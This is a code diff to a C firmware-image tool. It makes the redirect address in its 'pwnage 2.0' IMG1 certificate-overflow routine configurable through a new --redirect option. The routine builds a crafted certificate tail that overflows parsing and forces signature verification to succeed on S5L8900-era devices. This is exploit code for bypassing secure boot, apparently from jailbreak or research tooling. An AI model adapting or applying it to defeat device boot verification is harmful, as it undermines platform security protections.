@@ -638,13 +638,13 @@ static int container_replace(const char *source, const char *payload,
   return result;
 }
 
-static void pwnage_tail(unsigned char t[0x54]) {
+/* 0x200057ec forces verify-success; a resident installer passes its own entry. */
+#define PWNAGE_DEFAULT_REDIRECT 0x200057ecU
+
+static void pwnage_tail(unsigned char t[0x54], uint32_t redirect) {
   memset(t, 0, 0x54);
   t[0x30] = 1;
-  t[0x50] = 0xec;
-  t[0x51] = 0x57;
-  t[0x52] = 0x00;
-  t[0x53] = 0x20;
+  wr(t + 0x50, redirect);
 }
 
 /* Stock S5L8900 IMG1 certificates are 0xc0a bytes; a pwnage 2.0 one is 0xc5e. */
@@ -666,7 +666,7 @@ static int pwnage_classify(const Blob *b, const Image *m, size_t *cert_start,
     return 0;
   }
   unsigned char tail[0x54];
-  pwnage_tail(tail);
+  pwnage_tail(tail, PWNAGE_DEFAULT_REDIRECT);
   if (len == 0xc5e && p[start + 0x8be] == 0x9f && p[start + 0xb08] == 0x55 &&
       !memcmp(p + b->n - 0x54, tail, 0x54)) {
     *cert_start = start;
@@ -677,7 +677,8 @@ static int pwnage_classify(const Blob *b, const Image *m, size_t *cert_start,
 }
 
 /* Overflow the IMG1 certificate: 0x54-byte tail and two flipped length bytes. */
-static int container_pwnage(const char *source, const char *output) {
+static int container_pwnage(const char *source, const char *output,
+                            uint32_t redirect) {
   Blob input = {0}, tmpl = {0}, out = {0};
   Image image;
   size_t start = 0;
@@ -694,7 +695,7 @@ static int container_pwnage(const char *source, const char *output) {
     return result;
   }
   unsigned char tail[0x54];
-  pwnage_tail(tail);
+  pwnage_tail(tail, redirect);
   tmpl.n = input.n + 0x54;
   tmpl.p = malloc(tmpl.n);
   if (!tmpl.p) {
@@ -943,7 +944,7 @@ int container_cli(int argc, char **argv) {
   const char *source = argv[1];
   const char *output = argc > 2 && argv[2][0] != '-' ? argv[2] : NULL;
   const char *template = NULL, *key_hex = NULL, *iv_hex = NULL;
-  const char *unknown = NULL, *device = NULL;
+  const char *unknown = NULL, *device = NULL, *redirect_hex = NULL;
   char combined_iv[33] = {0};
   int inspect = 0, raw = 0, compress = 0, decompress = 0;
   int pseudo_gid = 0, legacy = 0, pwnage = 0, k24 = 0;
@@ -953,6 +954,11 @@ int container_cli(int argc, char **argv) {
       inspect = 1;
     else if (!strcmp(argv[i], "--pwnage"))
       pwnage = 1;
+    else if (!strcmp(argv[i], "--redirect")) {
+      if (i + 1 == argc)
+        return cli_error("--redirect requires a hex address");
+      redirect_hex = argv[++i];
+    }
     else if (!strcmp(argv[i], "--24kpwn")) {
       k24 = 1;
       if (i + 1 == argc)
@@ -1023,9 +1029,14 @@ int container_cli(int argc, char **argv) {
   if (pwnage) {
     if (!output || inspect || template || raw || compress || decompress ||
         key_hex || iv_hex || pseudo_gid)
-      return cli_error("--pwnage requires only INPUT OUTPUT");
-    return container_pwnage(source, output);
+      return cli_error("--pwnage requires only INPUT OUTPUT [--redirect ADDR]");
+    uint32_t redirect = PWNAGE_DEFAULT_REDIRECT;
+    if (redirect_hex)
+      redirect = (uint32_t)strtoul(redirect_hex, NULL, 16);
+    return container_pwnage(source, output, redirect);
   }
+  if (redirect_hex)
+    return cli_error("--redirect only applies to --pwnage");
   if (inspect) {
     if (output || template || raw || compress || decompress || key_hex ||
         iv_hex || pseudo_gid)
